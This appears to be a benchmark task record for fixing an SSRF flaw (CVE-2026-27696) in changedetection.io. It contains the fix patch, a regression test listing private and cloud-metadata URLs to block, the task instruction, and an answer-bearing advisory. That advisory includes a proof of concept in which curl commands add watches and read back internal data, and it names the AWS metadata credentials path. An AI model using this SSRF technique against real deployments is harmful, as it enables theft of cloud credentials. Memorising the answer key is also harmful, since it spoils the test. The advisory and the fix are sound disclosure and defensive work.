@@ -1,0 +1,296 @@
+{
+  "id": "GHSA-3c45-4pj5-ch7m",
+  "aliases": [
+    "CVE-2026-27696",
+    "PYSEC-2026-2126"
+  ],
+  "cwes": [
+    "CWE-918"
+  ],
+  "severity": "HIGH",
+  "package": "changedetection-io",
+  "repo": {
+    "owner": "dgtlmoon",
+    "name": "changedetection.io",
+    "url": "https://github.com/dgtlmoon/changedetection.io"
+  },
+  "base_commit": "a385c89abf44b52fcfa20c7c6a6dd3047c4c1eb5",
+  "fix_commit": "fe7aa38c651d73fe5f41ce09855fa8f97193747b",
+  "python_requires": ">= 3.10",
+  "changed_source_files": [
+    "changedetectionio/content_fetchers/requests.py",
+    "changedetectionio/store/__init__.py",
+    "changedetectionio/validate_url.py"
+  ],
+  "changed_test_files": [
+    "changedetectionio/tests/conftest.py",
+    "changedetectionio/tests/test_security.py"
+  ],
+  "source_patch": "diff --git a/changedetectionio/content_fetchers/requests.py b/changedetectionio/content_fetchers/requests.py\nindex 0e37ffa..87a6cf9 100644\n--- a/changedetectionio/content_fetchers/requests.py\n+++ b/changedetectionio/content_fetchers/requests.py\n@@ -1,4 +1,5 @@\n from loguru import logger\n+from urllib.parse import urljoin, urlparse\n import hashlib\n import os\n import re\n@@ -7,6 +8,7 @@ import asyncio\n from changedetectionio import strtobool\n from changedetectionio.content_fetchers.exceptions import BrowserStepsInUnsupportedFetcher, EmptyReply, Non200ErrorCodeReceived\n from changedetectionio.content_fetchers.base import Fetcher\n+from changedetectionio.validate_url import is_private_hostname\n \n \n # \"html_requests\" is listed as the default fetcher in store.py!\n@@ -79,14 +81,48 @@ class fetcher(Fetcher):\n         if strtobool(os.getenv('ALLOW_FILE_URI', 'false')) and url.startswith('file://'):\n             from requests_file import FileAdapter\n             session.mount('file://', FileAdapter())\n+\n+        allow_iana_restricted = strtobool(os.getenv('ALLOW_IANA_RESTRICTED_ADDRESSES', 'false'))\n+\n         try:\n+            # Fresh DNS check at fetch time — catches DNS rebinding regardless of add-time cache.\n+            if not allow_iana_restricted:\n+                parsed_initial = urlparse(url)\n+                if parsed_initial.hostname and is_private_hostname(parsed_initial.hostname):\n+                    raise Exception(f\"Fetch blocked: '{url}' resolves to a private/reserved IP address. \"\n+                                    f\"Set ALLOW_IANA_RESTRICTED_ADDRESSES=true to allow.\")\n+\n             r = session.request(method=request_method,\n                                 data=request_body.encode('utf-8') if type(request_body) is str else request_body,\n                                 url=url,\n                                 headers=request_headers,\n                                 timeout=timeout,\n                                 proxies=proxies,\n-                                verify=False)\n+                                verify=False,\n+                                allow_redirects=False)\n+\n+            # Manually follow redirects so each hop's resolved IP can be validated,\n+            # preventing SSRF via an open redirect on a public host.\n+            current_url = url\n+            for _ in range(10):\n+                if not r.is_redirect:\n+                    break\n+                location = r.headers.get('Location', '')\n+                redirect_url = urljoin(current_url, location)\n+                if not allow_iana_restricted:\n+                    parsed_redirect = urlparse(redirect_url)\n+                    if parsed_redirect.hostname and is_private_hostname(parsed_redirect.hostname):\n+                        raise Exception(f\"Redirect blocked: '{redirect_url}' resolves to a private/reserved IP address.\")\n+                current_url = redirect_url\n+                r = session.request('GET', redirect_url,\n+                                    headers=request_headers,\n+                                    timeout=timeout,\n+                                    proxies=proxies,\n+                                    verify=False,\n+                                    allow_redirects=False)\n+            else:\n+                raise Exception(\"Too many redirects\")\n+\n         except Exception as e:\n             msg = str(e)\n             if proxies and 'SOCKSHTTPSConnectionPool' in msg:\ndiff --git a/changedetectionio/store/__init__.py b/changedetectionio/store/__init__.py\nindex f5884cf..70561c5 100644\n--- a/changedetectionio/store/__init__.py\n+++ b/changedetectionio/store/__init__.py\n@@ -728,8 +728,11 @@ class ChangeDetectionStore(DatastoreUpdatesMixin, FileSavingDataStore):\n                 return False\n \n         if not is_safe_valid_url(url):\n-            flash(gettext('Watch protocol is not permitted or invalid URL format'), 'error')\n-\n+            from flask import has_request_context\n+            if has_request_context():\n+                flash(gettext('Watch protocol is not permitted or invalid URL format'), 'error')\n+            else:\n+                logger.error(f\"add_watch: URL '{url}' is not permitted or invalid, skipping.\")\n             return None\n \n         # Check PAGE_WATCH_LIMIT if set\ndiff --git a/changedetectionio/validate_url.py b/changedetectionio/validate_url.py\nindex 1cb208d..e942b16 100644\n--- a/changedetectionio/validate_url.py\n+++ b/changedetectionio/validate_url.py\n@@ -1,3 +1,5 @@\n+import ipaddress\n+import socket\n from functools import lru_cache\n from loguru import logger\n from urllib.parse import urlparse, urlunparse, parse_qsl, urlencode\n@@ -56,6 +58,23 @@ def normalize_url_encoding(url):\n         return url\n \n \n+def is_private_hostname(hostname):\n+    \"\"\"Return True if hostname resolves to an IANA-restricted (private/reserved) IP address.\n+\n+    Fails closed: unresolvable hostnames return True (block them).\n+    Never cached — callers that need fresh DNS resolution (e.g. at fetch time) can call\n+    this directly without going through the lru_cached is_safe_valid_url().\n+    \"\"\"\n+    try:\n+        for info in socket.getaddrinfo(hostname, None):\n+            ip = ipaddress.ip_address(info[4][0])\n+            if ip.is_private or ip.is_loopback or ip.is_link_local or ip.is_reserved:\n+                return True\n+    except socket.gaierror:\n+        return True\n+    return False\n+\n+\n @lru_cache(maxsize=10000)\n def is_safe_valid_url(test_url):\n     from changedetectionio import strtobool\n@@ -119,4 +138,12 @@ def is_safe_valid_url(test_url):\n         logger.warning(f'URL f\"{test_url}\" failed validation, aborting.')\n         return False\n \n+    # Block IANA-restricted (private/reserved) IP addresses unless explicitly allowed.\n+    # This is an add-time check; fetch-time re-validation in requests.py handles DNS rebinding.\n+    if not strtobool(os.getenv('ALLOW_IANA_RESTRICTED_ADDRESSES', 'false')):\n+        parsed = urlparse(test_url)\n+        if parsed.hostname and is_private_hostname(parsed.hostname):\n+            logger.warning(f'URL \"{test_url}\" resolves to a private/reserved IP address, aborting.')\n+            return False\n+\n     return True\n",
+  "test_patch": "diff --git a/changedetectionio/tests/conftest.py b/changedetectionio/tests/conftest.py\nindex 9212681..6da101c 100644\n--- a/changedetectionio/tests/conftest.py\n+++ b/changedetectionio/tests/conftest.py\n@@ -13,6 +13,10 @@ import sys\n # When test server is slow/unresponsive, workers fail fast instead of holding UUIDs for 45s\n # This prevents exponential priority growth from repeated deferrals (priority × 10 each defer)\n os.environ['DEFAULT_SETTINGS_REQUESTS_TIMEOUT'] = '5'\n+# Test server runs on localhost (127.0.0.1) which is a private IP.\n+# Allow it globally so all existing tests keep working; test_ssrf_protection\n+# uses monkeypatch to temporarily override this for its own assertions.\n+os.environ['ALLOW_IANA_RESTRICTED_ADDRESSES'] = 'true'\n \n from changedetectionio.flask_app import init_app_secret, changedetection_app\n from changedetectionio.tests.util import live_server_setup, new_live_server_setup\ndiff --git a/changedetectionio/tests/test_security.py b/changedetectionio/tests/test_security.py\nindex a76944c..b7e5e2b 100644\n--- a/changedetectionio/tests/test_security.py\n+++ b/changedetectionio/tests/test_security.py\n@@ -1,4 +1,5 @@\n import os\n+import pytest\n \n from flask import url_for\n \n@@ -579,3 +580,131 @@ def test_static_directory_traversal(client, live_server, measure_memory_usage, d\n     # Should get 403 (not authenticated) or 404 (file not found), not a path traversal\n     assert res.status_code in [403, 404]\n \n+\n+def test_ssrf_private_ip_blocked(client, live_server, monkeypatch, measure_memory_usage, datastore_path):\n+    \"\"\"\n+    SSRF protection: IANA-reserved/private IP addresses must be blocked by default.\n+\n+    Covers:\n+    1. is_private_hostname() correctly classifies all reserved ranges\n+    2. is_safe_valid_url() rejects private-IP URLs at add-time (env var off)\n+    3. is_safe_valid_url() allows private-IP URLs when ALLOW_IANA_RESTRICTED_ADDRESSES=true\n+    4. UI form rejects private-IP URLs and shows the standard error message\n+    5. Requests fetcher blocks fetch-time DNS rebinding (fresh check on every fetch)\n+    6. Requests fetcher blocks redirects that lead to a private IP (open-redirect bypass)\n+\n+    conftest.py sets ALLOW_IANA_RESTRICTED_ADDRESSES=true globally so the test\n+    server (localhost) keeps working for all other tests.  monkeypatch temporarily\n+    overrides it to 'false' here, and is automatically restored after the test.\n+    \"\"\"\n+    from unittest.mock import patch, MagicMock\n+    from changedetectionio.validate_url import is_safe_valid_url, is_private_hostname\n+\n+    monkeypatch.setenv('ALLOW_IANA_RESTRICTED_ADDRESSES', 'false')\n+    # Clear any URL results cached while the env var was 'true'\n+    is_safe_valid_url.cache_clear()\n+\n+    # ------------------------------------------------------------------\n+    # 1. is_private_hostname() — unit tests across all reserved ranges\n+    # ------------------------------------------------------------------\n+    private_hosts = [\n+        '127.0.0.1',          # loopback\n+        '10.0.0.1',           # RFC 1918\n+        '172.16.0.1',         # RFC 1918\n+        '192.168.1.1',        # RFC 1918\n+        '169.254.169.254',    # link-local / AWS metadata endpoint\n+        '::1',                # IPv6 loopback\n+        'fc00::1',            # IPv6 unique local\n+        'fe80::1',            # IPv6 link-local\n+    ]\n+    for host in private_hosts:\n+        assert is_private_hostname(host), f\"{host} should be identified as private/reserved\"\n+\n+    for host in ['8.8.8.8', '1.1.1.1']:\n+        assert not is_private_hostname(host), f\"{host} should be identified as public\"\n+\n+    # ------------------------------------------------------------------\n+    # 2. is_safe_valid_url() blocks private-IP URLs (env var off)\n+    # ------------------------------------------------------------------\n+    blocked_urls = [\n+        'http://127.0.0.1/',\n+        'http://10.0.0.1/',\n+        'http://172.16.0.1/',\n+        'http://192.168.1.1/',\n+        'http://169.254.169.254/',\n+        'http://169.254.169.254/latest/meta-data/iam/security-credentials/',\n+        'http://[::1]/',\n+        'http://[fc00::1]/',\n+        'http://[fe80::1]/',\n+    ]\n+    for url in blocked_urls:\n+        assert not is_safe_valid_url(url), f\"{url} should be blocked by is_safe_valid_url\"\n+\n+    # ------------------------------------------------------------------\n+    # 3. ALLOW_IANA_RESTRICTED_ADDRESSES=true bypasses the block\n+    # ------------------------------------------------------------------\n+    monkeypatch.setenv('ALLOW_IANA_RESTRICTED_ADDRESSES', 'true')\n+    is_safe_valid_url.cache_clear()\n+    assert is_safe_valid_url('http://127.0.0.1/'), \\\n+        \"Private IP should be allowed when ALLOW_IANA_RESTRICTED_ADDRESSES=true\"\n+\n+    # Restore the block for the remaining assertions\n+    monkeypatch.setenv('ALLOW_IANA_RESTRICTED_ADDRESSES', 'false')\n+    is_safe_valid_url.cache_clear()\n+\n+    # ------------------------------------------------------------------\n+    # 4. UI form rejects private-IP URLs\n+    # ------------------------------------------------------------------\n+    for url in ['http://127.0.0.1/', 'http://169.254.169.254/latest/meta-data/']:\n+        res = client.post(\n+            url_for('ui.ui_views.form_quick_watch_add'),\n+            data={'url': url, 'tags': ''},\n+            follow_redirects=True\n+        )\n+        assert b'Watch protocol is not permitted or invalid URL format' in res.data, \\\n+            f\"UI should reject {url}\"\n+\n+    # ------------------------------------------------------------------\n+    # 5. Fetch-time DNS-rebinding check in the requests fetcher\n+    #    Simulates: URL passed add-time validation with a public IP, but\n+    #    by fetch time DNS has been rebound to a private IP.\n+    # ------------------------------------------------------------------\n+    from changedetectionio.content_fetchers.requests import fetcher as RequestsFetcher\n+\n+    f = RequestsFetcher()\n+\n+    with patch('changedetectionio.content_fetchers.requests.is_private_hostname', return_value=True):\n+        with pytest.raises(Exception, match='private/reserved'):\n+            f._run_sync(\n+                url='http://example.com/',\n+                timeout=5,\n+                request_headers={},\n+                request_body=None,\n+                request_method='GET',\n+            )\n+\n+    # ------------------------------------------------------------------\n+    # 6. Redirect-to-private-IP blocked (open-redirect SSRF bypass)\n+    #    Public host returns a 302 pointing at an IANA-reserved address.\n+    # ------------------------------------------------------------------\n+    mock_redirect = MagicMock()\n+    mock_redirect.is_redirect = True\n+    mock_redirect.status_code = 302\n+    mock_redirect.headers = {'Location': 'http://169.254.169.254/latest/meta-data/'}\n+\n+    def _private_only_for_redirect(hostname):\n+        # Initial host is \"public\"; the redirect target is private\n+        return hostname in {'169.254.169.254', '10.0.0.1', '172.16.0.1',\n+                            '192.168.0.1', '127.0.0.1', '::1'}\n+\n+    with patch('changedetectionio.content_fetchers.requests.is_private_hostname',\n+               side_effect=_private_only_for_redirect):\n+        with patch('requests.Session.request', return_value=mock_redirect):\n+            with pytest.raises(Exception, match='Redirect blocked'):\n+                f._run_sync(\n+                    url='http://example.com/',\n+                    timeout=5,\n+                    request_headers={},\n+                    request_body=None,\n+                    request_method='GET',\n+                )\n",
+  "summary": "changedetection.io is Vulnerable to SSRF via Watch URLs",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `changedetection-io` has a security vulnerability (CWE-918). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "tests.test_security::test_ssrf_private_ip_blocked"
+  ],
+  "p2p_tests": [
+    "tests.test_security::test_bad_access",
+    "tests.test_security::test_favicon",
+    "tests.test_security::test_file_slash_access",
+    "tests.test_security::test_login_redirect_from_protected_page",
+    "tests.test_security::test_login_redirect_safe_urls",
+    "tests.test_security::test_login_redirect_with_password",
+    "tests.test_security::test_logout_with_redirect",
+    "tests.test_security::test_static_directory_traversal"
+  ],
+  "test_files": [
+    "changedetectionio/tests/conftest.py",
+    "changedetectionio/tests/test_security.py"
+  ],
+  "python": "3.10",
+  "n_before_pass": 8,
+  "n_after_pass": 9,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "aenum==2.2.6",
+    "aniso8601==10.0.1",
+    "annotated-types==0.8.0",
+    "appdirs==1.4.4",
+    "apprise==1.9.7",
+    "arrow==1.4.0",
+    "attrs==26.1.0",
+    "babel==2.18.0",
+    "backports.asyncio.runner==1.2.0",
+    "backports.zstd==1.8.0",
+    "beautifulsoup4==4.14.3",
+    "bidict==0.23.1",
+    "blinker==1.9.0",
+    "brotli==1.2.1",
+    "certifi==2026.10.23",
+    "cffi==2.1.1",
+    "cfgv==3.5.0",
+    "chardet==7.7.0",
+    "charset-normalizer==3.5.2",
+    "click==8.5.1",
+    "cryptography==44.0.0",
+    "diff-match-patch==20241021",
+    "distlib==0.4.4",
+    "elementpath==5.1.1",
+    "et_xmlfile==2.0.0",
+    "exceptiongroup==1.3.1",
+    "execnet==2.1.2",
+    "extruct==0.18.0",
+    "feedgen==1.0.0",
+    "feedparser==6.0.14",
+    "feedparser-sgmllib==2.1.0",
+    "filelock==4.1.0",
+    "Flask==3.1.3",
+    "flask-babel==4.0.0",
+    "Flask-Compress==1.26",
+    "flask-cors==6.0.5",
+    "Flask-Login==0.6.3",
+    "flask-paginate==2026.10.22",
+    "Flask-RESTful==0.3.10",
+    "Flask-SocketIO==5.7.2",
+    "Flask-WTF==1.3.0",
+    "freezegun==1.5.5",
+    "gevent==26.9.0",
+    "greenlet==3.5.6",
+    "h11==0.16.0",
+    "html-text==0.7.1",
+    "html5lib==1.1",
+    "identify==2.6.20",
+    "idna==3.20",
+    "iniconfig==2.3.1",
+    "inscriptis==2.7.5",
+    "isodate==0.7.2",
+    "itsdangerous==2.2.0",
+    "Jinja2==3.1.6",
+    "jq==1.13.0",
+    "jsonpath-ng==1.7.0",
+    "jsonschema==4.26.0",
+    "jsonschema-path==0.4.6",
+    "jsonschema-specifications==2025.9.1",
+    "jstyleson==0.0.2",
+    "lazy-object-proxy==1.12.0",
+    "Levenshtein==0.27.4",
+    "linkify-it-py==2.2.0",
+    "loguru==0.8.0",
+    "lxml==6.1.3",
+    "lxml_html_clean==0.4.6",
+    "Markdown==3.10.3",
+    "MarkupSafe==3.0.4",
+    "mf2py==2.0.2",
+    "mock==5.2.0",
+    "more-itertools==11.1.0",
+    "mypy_extensions==1.2.0",
+    "nodeenv==1.12.0",
+    "nose==1.3.7",
+    "oauthlib==4.0.1",
+    "openapi-core==0.23.1",
+    "openapi-schema-validator==0.8.1",
+    "openapi-spec-validator==0.8.5",
+    "openpyxl==3.1.5",
+    "ordered-set==4.1.0",
+    "orjson==3.13.0",
+    "outcome==1.3.0.post0",
+    "packaging==26.3",
+    "paho-mqtt==2.2.0",
+    "panzi-json-logic==1.0.1",
+    "pathable==0.5.0",
+    "pillow==12.3.0",
+    "pip==23.0.1",
+    "platformdirs==4.12.4",
+    "pluggy==1.7.0",
+    "ply==3.11",
+    "pre_commit==4.6.2",
+    "price-parser==0.5.1",
+    "psutil==7.2.2",
+    "puremagic==1.30",
+    "pycparser==3.11",
+    "pydantic==2.14.3",
+    "pydantic-settings==2.15.0",
+    "pydantic_core==2.50.4",
+    "pyee==13.0.1",
+    "Pygments==2.21.0",
+    "pyparsing==3.3.3",
+    "pyppeteer-ng==2.0.0rc13",
+    "pyppeteerstealth==0.0.5",
+    "pyrdfa3==3.6.5",
+    "PySocks==1.7.1",
+    "pytest==9.2.0",
+    "pytest-asyncio==1.5.0",
+    "pytest-flask==1.3.0",
+    "pytest-mock==3.17.0",
+    "pytest-xdist==3.8.0",
+    "python-dateutil==3.0.0",
+    "python-discovery==1.9.5",
+    "python-dotenv==1.2.4",
+    "python-engineio==4.15.1",
+    "python-socketio==5.18.1",
+    "pytz==2026.6",
+    "PyYAML==6.0.3",
+    "RapidFuzz==3.14.5",
+    "rdflib==7.6.0",
+    "referencing==0.37.0",
+    "requests==2.34.2",
+    "requests-file==3.0.1",
+    "requests-mock==1.12.1",
+    "requests-oauthlib==2.0.0",
+    "responses==0.26.3",
+    "rfc3339-validator==0.1.4",
+    "rpds-py==0.30.0",
+    "ruff==0.17.5",
+    "selenium==4.31.0",
+    "setuptools==79.0.1",
+    "simple-websocket==1.1.0",
+    "six==1.17.0",
+    "sniffio==1.3.1",
+    "sortedcontainers==2.4.0",
+    "soupsieve==2.10",
+    "timeago==1.0.16",
+    "tomli==2.5.0",
+    "tqdm==4.70.1",
+    "trio==0.35.0",
+    "trio-websocket==0.12.2",
+    "typing-inspect==0.5.0",
+    "typing-inspection==0.4.5",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==1.26.20",
+    "validators==0.35.0",
+    "virtualenv==21.15.6",
+    "w3lib==2.5.0",
+    "webencodings==0.6.1",
+    "websocket-client==1.9.2",
+    "websockets==10.4",
+    "Werkzeug==3.1.6",
+    "wheel==0.46.3",
+    "wsproto==1.3.2",
+    "WTForms==3.2.2",
+    "zope.event==6.2",
+    "zope.interface==8.6"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-3c45-4pj5-ch7m",
+      "summary": "changedetection.io is Vulnerable to SSRF via Watch URLs",
+      "details": "## Summary\n\nChangedetection.io is vulnerable to Server-Side Request Forgery (SSRF) because the URL validation function `is_safe_valid_url()` does not validate the resolved IP address of watch URLs against private, loopback, or link-local address ranges. An authenticated user (or any user when no password is configured, which is the default) can add a watch for internal network URLs such as:\n\n- `http://169.254.169.254`\n- `http://10.0.0.1/`\n- `http://127.0.0.1/`\n\nThe application fetches these URLs server-side, stores the response content, and makes it viewable through the web UI — enabling full data exfiltration from internal services.\n\nThis is particularly severe because:\n\n- The fetched content is stored and viewable - this is not a blind SSRF\n- Watches are fetched periodically - creating a persistent SSRF that continuously accesses internal resources\n- By default, no password is set - the web UI is accessible without authentication\n- Self-hosted deployments typically run on cloud infrastructure where `169.254.169.254` returns real IAM credentials\n\n---\n\n## Details\n\nThe URL validation function `is_safe_valid_url()` in `changedetectionio/validate_url.py` (lines 60–122) validates the URL protocol (http/https/ftp) and format using the `validators` library, but does not perform any DNS resolution or IP address validation:\n\n```python\n# changedetectionio/validate_url.py:60-122\n@lru_cache(maxsize=1000)\ndef is_safe_valid_url(test_url):\n\n    safe_protocol_regex = '^(http|https|ftp):'\n\n    # Check protocol\n    pattern = re.compile(os.getenv('SAFE_PROTOCOL_REGEX', safe_protocol_regex), re.IGNORECASE)\n    if not pattern.match(test_url.strip()):\n        return False\n\n    # Check URL format\n    if not validators.url(test_url, simple_host=True):\n        return False\n\n    return True  # No IP address validation performed\n```\n\nThe HTTP fetcher in `changedetectionio/content_fetchers/requests.py` (lines 83–89) then makes the request without any additional IP validation:\n\n```python\n# changedetectionio/content_fetchers/requests.py:83-89\nr = session.request(method=request_method,\n                    url=url,            # User-provided URL, no IP validation\n                    headers=request_headers,\n                    timeout=timeout,\n                    proxies=proxies,\n                    verify=False)\n```\nThe response content is stored and made available to the user:\n\n```python\n# changedetectionio/content_fetchers/requests.py:140-142\nself.content = r.text     # Text content stored\nself.raw_content = r.content  # Raw bytes stored\n```\nThis validation gap exists in all entry points that accept watch URLs:\n\n- Web UI: `changedetectionio/store/__init__.py:718`\n- REST API: `changedetectionio/api/watch.py:163, 428`\n- Import API: `changedetectionio/api/import.py:188`\n\nAll use the same `is_safe_valid_url()` function, so a single fix addresses all paths.\n\n---\n\n## PoC\n\n### Prerequisites\n\n- A changedetection.io instance (Docker deployment)\n- Network access to the instance (default port 5000)\n\n### Step 1: Deploy changedetection.io with an internal service\n\nCreate `internal-service.py`:\n```python\n#!/usr/bin/env python3\nfrom http.server import HTTPServer, BaseHTTPRequestHandler\nimport json\nclass H(BaseHTTPRequestHandler):\n    def do_GET(self):\n        self.send_response(200)\n        self.send_header('Content-Type', 'application/json')\n        self.end_headers()\n        self.wfile.write(json.dumps({\n            'Code': 'Success',\n            'AccessKeyId': 'AKIAIOSFODNN7EXAMPLE',\n            'SecretAccessKey': 'wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY',\n            'Token': 'FwoGZXIvYXdzEBYaDExampleSessionToken'\n        }).encode())\nHTTPServer(('0.0.0.0', 80), H).serve_forever()\n```\n\nCreate `Dockerfile.internal`:\n```\nFROM python:3.11-slim\nCOPY internal-service.py /server.py\nCMD [\"python3\", \"/server.py\"]\n```\n\nCreate `docker-compose.yml`:\n```yaml\nversion: \"3.8\"\nservices:\n  changedetection:\n    image: ghcr.io/dgtlmoon/changedetection.io\n    ports:\n      - \"5000:5000\"\n    volumes:\n      - ./datastore:/datastore\n\n  internal-service:\n    build:\n      context: .\n      dockerfile: Dockerfile.internal\n```\n\nStart the stack:\n\n```bash\ndocker compose up -d\n```\n\n### Step 2: Add a watch for the internal service\n\nOpen `http://localhost:5000/` in a browser (no password required by default).\n\nIn the URL field, enter:\n```\nhttp://internal-service/\n```\nClick **Watch** and wait for the first check to complete.\n\n### Step 3: View the exfiltrated data\n\nClick on the watch entry, then click **Preview**. The page displays the internal service’s response containing the simulated credentials:\n```json\n{\n  \"Code\": \"Success\",\n  \"AccessKeyId\": \"AKIAIOSFODNN7EXAMPLE\",\n  \"SecretAccessKey\": \"wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY\",\n  ...\n}\n```\n<img width=\"2291\" height=\"780\" alt=\"Screenshot 2026-02-16 084212\" src=\"https://github.com/user-attachments/assets/115b69fb-ea10-4c47-a38c-409ede0e03cd\" />\n\n### Step 4: Verify via API (alternative)\n```bash\n# Get the API key (visible in Settings page of the unauthenticated web UI)\nAPI_KEY=$(docker compose exec changedetection cat /datastore/url-watches.json | \\\n  python3 -c \"import sys,json; print(json.load(sys.stdin)['settings']['application']['api_access_token'])\")\n\n# Create a watch via API\nWATCH_RESPONSE=$(curl -s -X POST \"http://localhost:5000/api/v1/watch\" \\\n  -H \"x-api-key: $API_KEY\" \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"url\": \"http://internal-service/\"}')\n\nWATCH_UUID=$(echo \"$WATCH_RESPONSE\" | python3 -c \"import sys,json; print(json.load(sys.stdin)['uuid'])\")\necho \"Watch created: $WATCH_UUID\"\n\n# Wait for the first fetch to complete\necho \"Waiting 30s for first fetch...\"\nsleep 30\n\n# Retrieve the exfiltrated data via API\nLATEST_TS=$(curl -s \"http://localhost:5000/api/v1/watch/$WATCH_UUID/history\" \\\n  -H \"x-api-key: $API_KEY\" | \\\n  python3 -c \"import sys,json; h=json.load(sys.stdin); print(sorted(h.keys())[-1]) if h else print('')\")\n\necho \"=== EXFILTRATED DATA ===\"\ncurl -s \"http://localhost:5000/api/v1/watch/$WATCH_UUID/history/$LATEST_TS\" \\\n  -H \"x-api-key: $API_KEY\"\n```\nExpected output — the internal service’s response containing simulated credentials:\n```json\n{\n  \"Code\": \"Success\",\n  \"AccessKeyId\": \"AKIAIOSFODNN7EXAMPLE\",\n  \"SecretAccessKey\": \"wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY\",\n  ...\n}\n```\n\nIn a real cloud deployment, replacing `http://internal-service/` with:\n\n```bash\nhttp://169.254.169.254/latest/meta-data/iam/security-credentials/\n```\nwould return real AWS IAM credentials.\n\n<img width=\"1140\" height=\"607\" alt=\"Screenshot 2026-02-16 084407\" src=\"https://github.com/user-attachments/assets/cb1f5c02-6604-49e6-9e26-13406b190b45\" />\n\n---\n\n## Impact\n\n**Who is impacted:**  \nAll self-hosted changedetection.io deployments, particularly those running on cloud infrastructure (AWS, GCP, Azure) where the instance metadata service at `169.254.169.254` is accessible.\n\n**What an attacker can do:**\n\n- **Steal cloud credentials:** Access the cloud metadata endpoint to obtain IAM credentials, service account tokens, or managed identity tokens\n- **Scan internal networks:** Discover internal services by adding watches for internal IP ranges and observing responses\n- **Access internal services:** Read data from internal APIs, databases, and admin interfaces that are not exposed to the internet\n- **Persistent access:** Watches are fetched periodically on a configurable schedule, providing continuous access to internal resources\n- **No authentication required by default:** The web UI has no password set by default, allowing any user with network access to exploit this vulnerability\n\n---\n\n### Suggested Remediation\n\nAdd IP address validation to `is_safe_valid_url()` in `changedetectionio/validate_url.py`:\n\n```python\nimport ipaddress\nimport socket\n\nBLOCKED_NETWORKS = [\n    ipaddress.ip_network('127.0.0.0/8'),     # Loopback\n    ipaddress.ip_network('10.0.0.0/8'),      # Private (RFC 1918)\n    ipaddress.ip_network('172.16.0.0/12'),   # Private (RFC 1918)\n    ipaddress.ip_network('192.168.0.0/16'),  # Private (RFC 1918)\n    ipaddress.ip_network('169.254.0.0/16'),  # Link-local / Cloud metadata\n    ipaddress.ip_network('::1/128'),         # IPv6 loopback\n    ipaddress.ip_network('fc00::/7'),        # IPv6 unique local\n    ipaddress.ip_network('fe80::/10'),       # IPv6 link-local\n]\n\ndef is_private_ip(hostname):\n    \"\"\"Check if a hostname resolves to a private/reserved IP address.\"\"\"\n    try:\n        for info in socket.getaddrinfo(hostname, None):\n            ip = ipaddress.ip_address(info[4][0])\n            for network in BLOCKED_NETWORKS:\n                if ip in network:\n                    return True\n    except socket.gaierror:\n        return True  # Block unresolvable hostnames\n    return False\n```\n\nThen add to `is_safe_valid_url()` before the final `return True`:\n\n```python\n# Check for private/reserved IP addresses\nparsed = urlparse(test_url)\nif parsed.hostname and is_private_ip(parsed.hostname):\n    logger.warning(f\"URL '{test_url}' resolves to a private/reserved IP address\")\n    return False\n```\n\nAn environment variable (e.g., `ALLOW_PRIVATE_IPS=true`) could be provided for users who intentionally need to monitor internal services.",
+      "aliases": [
+        "CVE-2026-27696",
+        "PYSEC-2026-2126"
+      ],
+      "published": "2026-02-25T19:08:18Z",
+      "modified": "2026-07-13T07:26:55.387888707Z",
+      "severity": "HIGH",
+      "cwe_ids": [
+        "CWE-918"
+      ],
+      "affected": [
+        {
+          "package": "changedetection-io",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "0.54.1"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/dgtlmoon/changedetection.io/security/advisories/GHSA-3c45-4pj5-ch7m"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-27696"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/dgtlmoon/changedetection.io/commit/fe7aa38c651d73fe5f41ce09855fa8f97193747b"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/dgtlmoon/changedetection.io"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-3c45-4pj5-ch7m",
+      "related_advisories": [
+        {
+          "id": "PYSEC-2026-2126",
+          "summary": "",
+          "details": "changedetection.io is a free open source web page change detection tool. In versions prior to 0.54.1, changedetection.io is vulnerable to Server-Side Request Forgery (SSRF) because the URL validation function `is_safe_valid_url()` does not validate the resolved IP address of watch URLs against private, loopback, or link-local address ranges. An authenticated user (or any user when no password is configured, which is the default) can add a watch for internal network URLs. The application fetches these URLs server-side, stores the response content, and makes it viewable through the web UI — enabling full data exfiltration from internal services. Version 0.54.1 contains a fix for the issue.",
+          "source": "https://api.osv.dev/v1/vulns/PYSEC-2026-2126"
+        }
+      ],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "fe7aa38c651d73fe5f41ce09855fa8f97193747b",
+      "authored_at": "2026-02-23T21:43:25+01:00",
+      "committed_at": "2026-02-23T21:56:43+01:00",
+      "message": "CVE-2026-27696 - Server-Side Request Forgery (SSRF) via Watch URLs, set env var `ALLOW_IANA_RESTRICTED_ADDRESSES` to `true` to access IANA reserved URLs such as http://169.254.169.254, http://10.0.0.1/, http://127.0.0.1/, etc.",
+      "url": "https://github.com/dgtlmoon/changedetection.io/commit/fe7aa38c651d73fe5f41ce09855fa8f97193747b"
+    },
+    "pull_requests": [],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-13T18:40:51+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
